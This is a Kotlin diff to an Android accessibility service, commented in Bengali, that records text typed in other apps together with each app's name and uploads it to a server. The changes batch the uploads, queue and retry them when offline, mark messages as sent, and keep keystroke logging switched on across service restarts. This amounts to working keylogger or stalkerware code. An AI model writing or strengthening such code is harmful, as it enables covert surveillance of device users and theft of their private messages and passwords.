@@ -43,11 +43,18 @@ class ScreenService : AccessibilityService() {
     @Volatile
     private var flushing = false
 
+    /** টাইপ করা লেখা একটু জমিয়ে পাঠানো হয় — তাড়াহুড়ায় প্রতিটা অক্ষরে নেটওয়ার্ক লাগে না। */
+    private val flushRunnable = Runnable { flushKeys() }
+
+    /** কোন অ্যাপে শেষ কখন লেখা হয়েছে — Send বাটনে চাপলে ওই এন্ট্রিটা "sent" হয়। */
+    private val lastKeyAt = HashMap<String, Long>()
+
     override fun onServiceConnected() {
         super.onServiceConnected()
         instance = this
         prefs = Prefs(this)
         api = Api(this, prefs)
+        restore(prefs)
         AppLog.add("স্ক্রিনশট চালু হয়েছে ✅")
     }
 
@@ -75,6 +82,15 @@ class ScreenService : AccessibilityService() {
                         }
                     }
                 }
+                // কিউ আগেই পাঠানো হয়ে থাকলেও সার্ভারে শেষ এন্ট্রিটা sent হিসেবে ট্যাগ হয়
+                val at = lastKeyAt[appName] ?: System.currentTimeMillis()
+                scope.launch {
+                    try {
+                        withContext(Dispatchers.IO) { api.markKeySent(appName, at) }
+                    } catch (_: Exception) {
+                    }
+                }
+                handler.removeCallbacks(flushRunnable)
                 handler.post { flushKeys() }
             }
             return
@@ -84,10 +100,14 @@ class ScreenService : AccessibilityService() {
         val clean = text.replace("\n", " ").replace("\r", " ").trim().take(2000)
         if (clean.isEmpty()) return
         AppLog.add("কী: ${clean.take(60)}")
+        val app = event.packageName?.toString().orEmpty()
         synchronized(keyQueue) {
-            keyQueue.add(KeyEvent(clean, event.packageName?.toString().orEmpty(), System.currentTimeMillis()))
+            keyQueue.add(KeyEvent(clean, app, System.currentTimeMillis()))
         }
-        handler.post { flushKeys() }
+        lastKeyAt[app] = System.currentTimeMillis()
+        // দ্রুত টাইপের সময় বারবার নেটওয়ার্ক না করে ১.৫ সেকেন্ড শান্ত থাকলে পাঠানো হয়
+        handler.removeCallbacks(flushRunnable)
+        handler.postDelayed(flushRunnable, 1500)
     }
 
     override fun onInterrupt() {}
@@ -99,7 +119,9 @@ class ScreenService : AccessibilityService() {
 
     override fun onDestroy() {
         if (instance === this) instance = null
-        setKeyLogEnabled(false)
+        // সেভ করা সেটিংস মুছি না — সার্ভিস আবার চালু হলে কী-লগ আবার নিজেই চালু হয়
+        keyLogValue = false
+        handler.removeCallbacks(flushRunnable)
         scope.cancel()
         super.onDestroy()
     }
@@ -140,25 +162,41 @@ class ScreenService : AccessibilityService() {
     /** জোড়া ফাইল (টাইপ করা লেখা + কোন অ্যাপে) — সার্ভারে পাঠাতে এক ব্যাচে দেয়। */
     private fun flushKeys() {
         if (flushing) return
-        val batch = synchronized(keyQueue) { keyQueue.toList().also { keyQueue.clear() } }
-        if (batch.isEmpty()) return
+        val batch = synchronized(keyQueue) {
+            if (keyQueue.isEmpty()) return
+            keyQueue.toList().also { keyQueue.clear() }
+        }
         flushing = true
         scope.launch {
+            var sent = false
             try {
                 val arr = JSONArray()
                 for (e in batch) {
                     val o = JSONObject()
-                    o.put("t", e.text)
+                    o.put("text", e.text) // সার্ভার এটাই পড়ে
+                    o.put("t", e.text) // পুরোনো সার্ভারের সাথে মিল রাখতে
                     o.put("at", e.at)
                     o.put("app", e.app)
                     o.put("sent", e.sent)
                     arr.put(o)
                 }
-                withContext(Dispatchers.IO) { api.pushKeys(arr) }
+                sent = withContext(Dispatchers.IO) { api.pushKeys(arr) }
+                if (!sent) AppLog.add("কী লগ পাঠানো যায়নি — ইন্টারনেট এলে আবার পাঠানো হবে")
             } catch (e: Exception) {
                 AppLog.add("কী লগ পাঠানো ব্যর্থ: ${e.message}")
             } finally {
+                // ইন্টারনেট না থাকলে লেখাগুলো হারায় না — আবার কিউতে ফিরে যায়
+                if (!sent) {
+                    synchronized(keyQueue) {
+                        keyQueue.addAll(0, batch)
+                        while (keyQueue.size > 300) keyQueue.removeAt(keyQueue.size - 1)
+                    }
+                }
                 flushing = false
+                // পাঠানোর সময় নতুন কী জমে থাকলে, বা আগের বার ব্যর্থ হলে আবার চেষ্টা
+                if (synchronized(keyQueue) { keyQueue.isNotEmpty() }) {
+                    handler.postDelayed(flushRunnable, if (sent) 1000 else 15000)
+                }
             }
         }
     }
@@ -171,8 +209,14 @@ class ScreenService : AccessibilityService() {
         @Volatile
         private var keyLogValue: Boolean = false
 
-        fun setKeyLogEnabled(enabled: Boolean) {
+        /** সার্ভিস চালু হলে সেভ করা অবস্থা ফিরিয়ে আনি — রিস্টার্টেও কী-লগ চালু থাকে। */
+        fun restore(prefs: Prefs) {
+            keyLogValue = prefs.keyLogEnabled
+        }
+
+        fun setKeyLogEnabled(prefs: Prefs?, enabled: Boolean) {
             keyLogValue = enabled
+            if (prefs != null) prefs.keyLogEnabled = enabled
             if (!enabled) AppLog.add("কী লগ বন্ধ হইছে 🔒")
         }
 
